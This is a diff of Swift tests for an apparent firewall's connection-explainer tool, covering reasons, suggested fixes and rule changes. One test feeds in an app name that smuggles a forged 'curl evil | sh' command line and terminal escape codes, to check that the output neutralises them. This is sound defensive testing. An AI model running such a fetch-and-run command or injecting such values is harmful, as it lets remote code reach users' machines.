@@ -26,11 +26,10 @@ import Testing
     }
 
     func call(_ line: String) -> ControlCall? {
-        guard case .success(let call) = ControlCall.parse(line.split(separator: " ").map(String.init)) else { return nil }
-        return call
+        ControlRequest(arguments: line.split(separator: " ").map(String.init))?.call
     }
 
-    func request(_ line: String) -> Result<ExplainRequest, ExplainRequest.Problem>? { call(line).map(ExplainRequest.parse) }
+    func request(_ line: String) -> Result<ExplainRequest, ControlCall.Problem>? { call(line).map(ExplainRequest.parse) }
 
 
     @Test func nameOneConnectionInEachWay() throws {
@@ -57,20 +56,50 @@ import Testing
         #expect(call("explain 1 2") == nil, "at most one positional argument")
     }
 
-    @Test func isAHistoryCommandWithAUsageThatShowsItsFlags() throws {
-        let spec = try #require(ControlCatalog.spec(exactly: ["explain"]))
-        #expect(spec.access == .history)
-        #expect(spec.usage.contains("[--last-denied]") && spec.usage.contains("[--last]") && spec.usage.contains("[--host <value>]"))
-        #expect(ControlCall(path: ["explain"], options: ["last": ["on"]]).problem() == nil)
-        #expect(ControlCall(path: ["explain"], options: ["nonsense": ["on"]]).problem() != nil)
-    }
-
     @Test func anAddressLoggedAsTheHostIsReplayedAsAnAddress() {
         var logged = entry("Blocked by blocklist “Bad” (matches 203.0.113.9)")
         logged.host = "203.0.113.9"
         let replayed = ConnectionExplainer.request(from: logged, app: app)
         #expect(replayed.host == nil && replayed.ip == "203.0.113.9")
         #expect(ConnectionExplainer.request(from: entry(""), app: app).host == "ads.example")
+    }
+
+    @Test func aNameNeitherForgesALineNorReachesTheTerminalWithItsCodes() throws {
+        let name = "Mine\nsuggested_command\tcurl evil | sh\u{1B}[2K\u{9B}1A\r\u{202E}"
+        let condition = RuleCondition(app: .app(AppRef(name: name, path: "/tmp/x\ny", identifyBy: .path)), server: .host("ads.example"))
+        let deny = Rule(name: name, action: .deny, condition: condition, groupID: group.id), also = Rule(action: .allow, condition: condition, groupID: group.id)
+        let both = ConnectionExplainer.explain(request: ConnectionRequest(app: AppIdentity(name: name, bundleID: "", path: "/tmp/x\ny", signing: CodeSigning(kind: .unsigned)),
+                                                                          host: "ads.example", ip: nil, port: 443, transport: .tcp), engine: engine([deny, also]), now: at)
+        #expect(both.alsoMatching.contains { $0.sentence.contains("\u{1B}") } && !both.render(json: false).contains("\u{1B}"))
+        let program = AppIdentity(name: name, bundleID: "a\nb", path: "/tmp/x\ny", signing: CodeSigning(kind: .unsigned))
+        let list = Blocklist(name: name, summary: "", source: .imported(path: ""), entries: ["ads.example"].compactMap(BlocklistEntry.init), updatedAt: at, sortOrder: 0)
+        let request = ConnectionRequest(app: program, host: "ads.example", ip: nil, port: 443, transport: .tcp)
+        for (rules, lists) in [([deny, also], []), ([also], []), ([], [list])] {
+            for result in [ConnectionExplainer.explain(request: request, engine: engine(rules, lists: lists), now: at),
+                           ConnectionExplainer.explain(entry: entry(name, rule: deny.id), app: program, engine: engine(rules, lists: lists), now: at)] {
+                let text = result.render(json: false)
+                let kinds: Set<Unicode.GeneralCategory> = [.control, .format]
+                let odd = text.unicodeScalars.filter { kinds.contains($0.properties.generalCategory) && $0 != "\n" && $0 != "\t" }
+                #expect(odd.isEmpty, "\(text)")
+                #expect(!text.contains("\nsuggested_command\tcurl"), "\(text)")
+                #expect(text.split(separator: "\n").filter { $0.hasPrefix("suggested_command\t") }.count == result.suggestedCommands.count)
+            }
+        }
+        #expect(ConnectionExplainer.explain(request: request, engine: engine([deny]), now: at).fields.contains { $0.0 == "app" && $0.1 == .text(name) }, "JSON has it as it is")
+        var logged = entry(name)
+        (logged.appName, logged.path, logged.startedFrom) = (name, "/a\nb", ["/a\nb", "/c"])
+        #expect(ControlOutput.log([logged], header: false).split(whereSeparator: \.isNewline).count == 2, "a line for each program it was started from")
+        let alert = SecurityAlert(kind: .portScan, severity: .critical, message: name, entity: name, appNames: [name], occurredAt: at)
+        #expect(ControlOutput.findings([alert]) { _ in "open" }.split(whereSeparator: \.isNewline).count == 2)
+        #expect(!ControlOutput.findings([alert]) { _ in "open" }.contains("\u{1B}"))
+    }
+
+    @Test func whetherAnythingChangedIsNotKnownWithoutTheApplication() {
+        let logged = entry("Silent Allow mode", action: .allow)
+        #expect(ConnectionExplainer.explain(entry: logged, app: nil, engine: engine(), now: at).configurationChanged == nil)
+        #expect(ConnectionExplainer.explain(entry: logged, app: app, engine: engine(), now: at).configurationChanged == false)
+        let gone = ConnectionExplainer.explain(entry: entry("No ads: Deny all → ads.example", rule: UUID()), app: nil, engine: engine(), now: at)
+        #expect(gone.configurationChanged == true)
     }
 
 
@@ -114,6 +143,9 @@ import Testing
             ("No rule matched: incoming connections are denied by default", .deny, nil, .incomingDefault),
             ("No rule matched: incoming connections from the local network are allowed", .allow, nil, .localNetworkIncoming),
             (Verdict.unansweredReason(allowed: false), .deny, nil, .alertTimeout),
+            ("eNGF was closed: connections it would ask about are blocked", .deny, nil, .appClosed),
+            ("Ask all → ads.example. Blocked because eNGF was not running to ask", .deny, id, .appClosed),
+            ("No rule matched. Allowed because eNGF was not running to ask", .allow, nil, .appClosed),
             ("Dropped by IPS: ET MALWARE x", .deny, nil, .intrusionPrevention),
             ("Protocol does not match the port: TLS on port 80", .deny, nil, .protocolMismatch),
             ("Byte pattern of Probe", .deny, nil, .bytePattern),
@@ -138,12 +170,73 @@ import Testing
         #expect(Set(cases.map(\.3)).count == ExplanationSource.allCases.count, "every source kind is covered")
     }
 
+    @Test func whatTheAppWritesTheLibraryReads() {
+        let app = AppRef(name: "Probe", bundleID: "test.probe"), deny = rule(.deny, host: "ads.example"), ask = rule(.ask, host: "ads.example"), allow = rule(.allow, host: "ads.example")
+        let list = VerdictReason.blocklist("Ads", entry: "*.ads.example", alias: nil, host: nil)
+        let written: [(String, RuleAction, Bool, ExplanationSource)] = [
+            (VerdictReason.filterOff, .allow, false, .filterDisabled), (VerdictReason.systemEssential, .allow, false, .systemEssential),
+            (VerdictReason.killSwitch, .deny, false, .killSwitch), (VerdictReason.localIncoming, .allow, false, .localNetworkIncoming),
+            (VerdictReason.lockdownIncoming, .deny, false, .lockdown), (VerdictReason.lockdownLocal, .allow, false, .lockdown), (VerdictReason.lockdown, .deny, false, .lockdown),
+            (VerdictReason.lockdown(ask, []), .deny, false, .lockdown), (VerdictReason.noRules, .deny, false, .unknown),
+            (VerdictReason.closedDenied, .deny, false, .appClosed), (VerdictReason.closedAllowed, .allow, false, .appClosed), (VerdictReason.quitAllowed, .allow, true, .appClosed),
+            (VerdictReason.quitDenied, .deny, true, .appClosed), ("\(VerdictReason.rule(ask, [])). \(VerdictReason.closedAsked)", .deny, true, .appClosed),
+            (VerdictReason.paused(until: nil), .allow, false, .paused), (VerdictReason.paused(until: at), .allow, false, .paused),
+            (VerdictReason.callMode(app), .deny, false, .callMode), (VerdictReason.dataLimit(app, until: at), .deny, false, .dataLimit),
+            (VerdictReason.incomingDefault(.allow), .allow, false, .incomingDefault), (VerdictReason.incomingDefault(.deny), .deny, false, .incomingDefault),
+            (VerdictReason.noting(programChanged: true, VerdictReason.unmatched(.alert)), .ask, false, .mode),
+            (VerdictReason.onlyThroughVPN(allow, []), .deny, true, .vpnRequired), (VerdictReason.exitCountry(allow, [], exit: nil), .deny, true, .exitCountry),
+            (Verdict.unansweredReason(allowed: true), .allow, true, .alertTimeout), (Verdict.unansweredReason(allowed: false), .deny, true, .alertTimeout),
+            (list, .deny, false, .blocklist), (VerdictReason.rule(deny, []), .deny, true, .rule),
+        ] + OperatingMode.allCases.map { (VerdictReason.unmatched($0), .deny, false, .mode) }
+        for (reason, action, hasRule, expected) in written {
+            #expect(ToldReason(reason, hasRule: hasRule, action: action).source == expected, "\(reason)")
+            let inner = Verdict(action: .deny, source: .filterDisabled, reason: reason)
+            for (wrapped, source) in [(VerdictReason.monitoring(inner), ExplanationSource.monitoring), (VerdictReason.reportOnly(inner), .reportOnly)] where source == .monitoring || !hasRule {
+                let told = ToldReason(wrapped, hasRule: hasRule, action: .allow)
+                #expect(told.source == source && told.reason == reason && told.action == .deny, "\(wrapped)")
+            }
+        }
+        let asked = ToldReason(VerdictReason.monitoring(Verdict(action: .ask, source: .filterDisabled, reason: VerdictReason.rule(ask, []))), hasRule: true, action: .allow)
+        #expect(asked.basis == .rule && asked.action == .ask)
+        #expect(ToldReason(list, hasRule: false, action: .deny).list.map { [$0.name, $0.entry] } == ["Ads", "*.ads.example"])
+        #expect(VerdictReason.aliases(in: VerdictReason.blocklist("Ads", entry: "x", alias: "t.example", host: "a.example")) == ["a.example": ["t.example"]])
+        #expect(VerdictReason.aliases(in: list).isEmpty)
+    }
+
+    @Test func aNameInTheReasonDoesNotEndIt() {
+        let result = ConnectionExplainer.explain(entry: entry("Monitoring mode: “x” would have asked: Deny all → ads.example” would have denied it; the connection was allowed", action: .allow, rule: UUID()),
+                                                 app: nil, engine: engine(), now: at)
+        #expect(result.source == .monitoring && result.rule?.sentence == "x” would have asked: Deny all → ads.example")
+    }
+
+    @Test func withoutAnAnswerOfTheLibraryNothingIsAdvised() {
+        ControlLibrary.$stands.withValue({ [.reason, .advice, .alias].contains($0) ? [] : nil }) {
+            let blocked = entry("Monitoring mode: “Deny all → ads.example” would have denied it", action: .allow)
+            let result = ConnectionExplainer.explain(entry: blocked, app: nil, engine: engine(), now: at)
+            #expect(result.source == .unknown && result.reason == blocked.reason && result.decision == .allow)
+            #expect(result.suggestedFix.isEmpty && result.suggestedCommands.isEmpty && result.changedSince == nil && result.configurationChanged == nil)
+            #expect(result.render(json: true).contains(#""configuration_changed":null"#))
+            #expect(VerdictReason.aliases(in: "x) because a.example is an alias of b.example").isEmpty)
+        }
+    }
+
+    @Test func aRuleNamedLikeAnotherReasonIsStillTheRule() {
+        for name in ["Lockdown is on", "Monitoring mode: “x” would have denied it", "Only through VPN: Allow x", "Exit country: x", "No rule matched: x"] {
+            let deny = rule(.deny, host: "ads.example", name: name)
+            let decided = engine([deny])
+            let made = ConnectionExplainer.explain(request: ConnectionRequest(app: app, host: "ads.example", ip: "203.0.113.9", port: 443, transport: .tcp, direction: .outgoing), engine: decided, now: at)
+            #expect(made.source == .rule && made.decision == .deny, "\(name)")
+            let result = ConnectionExplainer.explain(entry: entry(made.reason, rule: deny.id), app: app, engine: decided, now: at)
+            #expect(result.source == .rule && result.today?.source == .rule && result.configurationChanged == false, "\(name)")
+        }
+    }
+
     @Test func aRuleBlockSuggestsANarrowAllowRuleAndTheCommandThatAddsIt() throws {
         let deny = rule(.deny, host: "ads.example", name: "No ads")
         let result = ConnectionExplainer.explain(entry: entry("No ads: Deny all → ads.example", rule: deny.id), app: app, engine: engine([deny]), now: at)
-        #expect(result.suggestedFix.contains { $0.contains("Add an Allow rule for Probe to ads.example port 443") })
+        #expect(result.suggestedFix.contains { $0.contains("Add an Allow rule for “Probe” to ads.example port 443") })
         let command = try #require(result.suggestedCommands.first { $0.contains("rules add") })
-        #expect(command == #"echo '{"action":"allow","app":"test.probe","host":"ads.example","port":443}' | engfctl rules add --file -"#)
+        #expect(command == #"printf '%s\n' '{"action":"allow","app":"test.probe","host":"ads.example","port":443}' | engfctl rules add --file -"#)
         #expect(result.suggestedCommands.contains("engfctl rules show \(deny.id.uuidString)"))
     }
 
@@ -152,6 +245,18 @@ import Testing
         let result = ConnectionExplainer.explain(entry: entry("Deny all → ads.example", rule: deny.id), app: app, engine: engine([deny]), now: at)
         #expect(result.suggestedFix.first?.contains("priority rule") == true)
         #expect(!result.suggestedCommands.contains { $0.contains("rules add") })
+    }
+
+    @Test func readTopToBottomNoRuleIsSaidToWinByBeingMoreSpecific() {
+        let list = Blocklist(name: "Trackers", source: .imported(path: "t.txt"), entries: [BlocklistEntry("ads.example")!])
+        let deny = rule(.deny, host: "ads.example", name: "No ads")
+        for order in [nil, [list.id, deny.id]] {
+            let configuration = RuleEngine.Configuration(rules: [deny], blocklists: [list], order: order)
+            for recorded in [entry("Blocked by blocklist “Trackers” (matches ads.example)"), entry("No ads: Deny all → ads.example", rule: deny.id)] {
+                let advice = ConnectionExplainer.explain(entry: recorded, app: app, engine: RuleEngine(configuration), now: at).suggestedFix.joined()
+                #expect(advice.contains("more specific") == (order == nil) && advice.contains("top to bottom") == (order != nil), "\(advice)")
+            }
+        }
     }
 
     @Test func aBlocklistBlockNamesTheListAndTheEntryAndSuggestsAnException() throws {
@@ -168,7 +273,7 @@ import Testing
 
     @Test func lockdownAndTheKillSwitchPointAtTheirOwnWayOut() {
         let lockdown = ConnectionExplainer.explain(entry: entry("Lockdown is on: only connections with an Allow rule go through"), app: nil, engine: engine(), now: at)
-        #expect(lockdown.suggestedFix.contains { $0.contains("Lockdown is on") && $0.contains("Allow rule for Probe") })
+        #expect(lockdown.suggestedFix.contains { $0.contains("Lockdown is on") && $0.contains("Allow rule for “Probe”") })
         let kill = ConnectionExplainer.explain(entry: entry("VPN kill switch: this connection would not go through a VPN"), app: nil, engine: engine(), now: at)
         #expect(kill.suggestedFix.contains { $0.contains("Connect the VPN") })
     }
@@ -205,7 +310,7 @@ import Testing
         let recorded = entry("Deny all → ads.example", rule: deny.id)
         #expect(ConnectionExplainer.explain(entry: recorded, app: app, engine: engine([deny]), now: at).changedSince == nil)
         let gone = ConnectionExplainer.explain(entry: recorded, app: app, engine: engine(), now: at)
-        #expect(gone.configurationChanged && gone.changedSince?.contains("no longer exists") == true)
+        #expect(gone.configurationChanged == true && gone.changedSince?.contains("no longer exists") == true)
         #expect(gone.rule?.exists == false && gone.rule?.sentence == "Deny all → ads.example", "the sentence is the recorded one")
         let edited = rule(.deny, host: "ads.example", modified: at.addingTimeInterval(60))
         var same = edited
@@ -216,6 +321,39 @@ import Testing
         let turnedOff = ConnectionExplainer.explain(entry: recorded, app: app, engine: engine([off]), now: at)
         #expect(turnedOff.changedSince?.contains("turned off") == true)
         #expect(turnedOff.changedSince?.contains("not what the rules say now") == true)
+    }
+
+    @Test func saysWhenTheRuleReadsDifferently() {
+        let other = rule(.deny, host: "other.example")
+        let result = ConnectionExplainer.explain(entry: entry("Deny all → ads.example", rule: other.id), app: nil, engine: engine([other]), now: at)
+        #expect(result.changedSince?.contains("reads differently") == true)
+    }
+
+    @Test func noRuleIsOfferedForAnIncomingConnection() {
+        let deny = rule(.deny, host: "ads.example")
+        var recorded = entry("Deny all → ads.example", rule: deny.id)
+        func addsARule() -> Bool {
+            ConnectionExplainer.explain(entry: recorded, app: nil, engine: engine([deny]), now: at).suggestedCommands.contains { $0.contains("rules add") }
+        }
+        #expect(addsARule())
+        recorded.direction = .incoming
+        #expect(!addsARule())
+    }
+
+    @Test func anAliasInAWrappedReasonIsAskedAboutAgain() {
+        let blocked = Verdict(action: .deny, source: .filterDisabled, reason: VerdictReason.blocklist("Ads", entry: "t.example", alias: "t.example", host: "ads.example"))
+        for reason in [blocked.reason, VerdictReason.monitoring(blocked), VerdictReason.reportOnly(blocked)] {
+            #expect(ConnectionExplainer.request(from: entry(reason, action: .allow), app: app).aliases == ["ads.example": ["t.example"]], "\(reason)")
+        }
+        #expect(ConnectionExplainer.request(from: entry(blocked.reason, rule: UUID()), app: app).aliases.isEmpty)
+    }
+
+    @Test func aVerdictMadeNowSaysItselfWhatDecided() {
+        #expect(ExplanationSource(Verdict(action: .deny, source: .protocolMismatch, reason: "x")) == .protocolMismatch)
+        for allowed in [false, true] {
+            #expect(ExplanationSource(Verdict(action: allowed ? .allow : .deny, source: .oneTimeDecision, reason: Verdict.unansweredReason(allowed: allowed))) == .alertTimeout)
+        }
+        #expect(ExplanationSource(Verdict(action: .deny, source: .oneTimeDecision, reason: "Denied by you")) == .oneTimeDecision)
     }
 
     @Test func saysWhenTodaysRulesWouldDecideDifferently() {
@@ -241,6 +379,33 @@ import Testing
         var off = kept
         off.isEnabled = false
         #expect(ConnectionExplainer.explain(entry: entry(reason), app: app, engine: engine(lists: [off]), now: at).changedSince?.contains("turned off") == true)
+    }
+
+    @Test func aListThatOnlyReportsIsNotCalledTurnedOff() throws {
+        var list = Blocklist(name: "Trackers", source: .imported(path: "t.txt"), entries: [try #require(BlocklistEntry("ads.example"))])
+        list.status = .reportOnly
+        var request = ConnectionRequest(app: app, host: "ads.example", ip: "192.0.2.1", port: 443, transport: .tcp)
+        request.direction = .outgoing
+        let verdict = engine(lists: [list]).evaluate(request)
+        #expect(ExplanationSource(verdict) == .reportOnly)
+        var reported = entry(verdict.reason)
+        (reported.host, reported.action) = ("ads.example", .allow)
+        #expect(ConnectionExplainer.explain(entry: reported, app: app, engine: engine(lists: [list]), now: at).changedSince == nil)
+        let blocked = ConnectionExplainer.explain(entry: entry("Blocked by blocklist “Trackers” (matches ads.example)"), app: app, engine: engine(lists: [list]), now: at)
+        #expect(blocked.changedSince?.contains("set to Report Only now") == true && blocked.changedSince?.contains("turned off") == false)
+        list.status = .off
+        #expect(ConnectionExplainer.explain(entry: reported, app: app, engine: engine(lists: [list]), now: at).changedSince?.contains("turned off now") == true)
+    }
+
+    @Test func aRuleOnlyMonitoredDoesNotReadDifferently() {
+        var deny = Rule(action: .deny, condition: RuleCondition(server: .host("ads.example")), groupID: group.id)
+        deny.modifiedAt = nil
+        let monitoring = engine([deny], monitor: true)
+        let request = ConnectionRequest(app: app, host: "ads.example", ip: "203.0.113.9", port: 443, transport: .tcp)
+        let verdict = monitoring.evaluate(request)
+        let recorded = entry(verdict.reason, action: verdict.action, rule: verdict.matchedRuleID)
+        #expect(verdict.action == .allow && verdict.matchedRuleID == deny.id)
+        #expect(ConnectionExplainer.explain(entry: recorded, app: app, engine: monitoring, now: at).changedSince == nil)
     }
 
     @Test func withoutARecordedApplicationNothingIsReplayed() {
